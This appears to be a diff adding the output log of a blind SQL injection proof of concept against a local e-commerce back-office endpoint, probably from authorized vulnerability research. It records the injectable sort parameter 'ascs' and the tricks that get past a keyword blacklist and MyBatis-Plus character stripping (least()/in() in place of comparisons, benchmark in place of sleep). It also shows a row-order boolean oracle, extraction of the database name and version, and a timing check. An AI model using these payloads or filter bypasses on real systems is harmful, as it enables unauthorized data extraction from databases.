@@ -1,0 +1,22 @@
+[*] Target: http://127.0.0.1:7500/goodsspu/page (back-office endpoint)
+
+[1] Baseline request: 2 record(s), id order: 2042590870771064833, 2043983789071441922
+[2] ascs=select -> code 200, no SQL error: the keyword is dropped by the black list of SqlFilterArgumentResolver
+[3] ascs=if(ascii(substr(database(),1,1))>100,id,name) -> code 500, SQL syntax error
+    The ">" never reaches MySQL. MyBatis-Plus 3.5.18.1 removes ' " < > & * + = # - ; and white space
+    from the sort column, so MySQL receives "ORDER BY if(ascii(substr(database(),1,1))100,id,name) ASC".
+    Database error: ... near '100,id,name) ASC LIMIT 10'
+[4] Boolean oracle: ascs=if(1,id,name) -> 2042590870771064833, 2043983789071441922
+                    ascs=if(0,id,name) -> 2043983789071441922, 2042590870771064833
+    Two different row orders: MySQL evaluates the injected expression in ORDER BY.
+[5] Blind extraction, binary search on "least(ascii(substr(<expr>,pos,1)),n) in(ascii(substr(<expr>,pos,1)))":
+    database() = 'joolun_ry'
+    version()  = '8.0.32'  (122 requests)
+[6] Time-based check with ascs=if(<cond>,benchmark(3000000,sha1(1)),id): cond 0 -> 0.04 s | cond 1 -> 2.27 s
+    The benchmark runs once per sorted row; "sleep" is black-listed, "benchmark" is not.
+
+[+] Result: VULNERABLE - http://127.0.0.1:7500/goodsspu/page
+    - boolean oracle: two different row orders for a true and a false condition
+    - blind extraction: database()='joolun_ry', version()='8.0.32'
+    - time-based delay: 2.27 s for a true condition vs 0.04 s for a false one
+    Total requests: 129
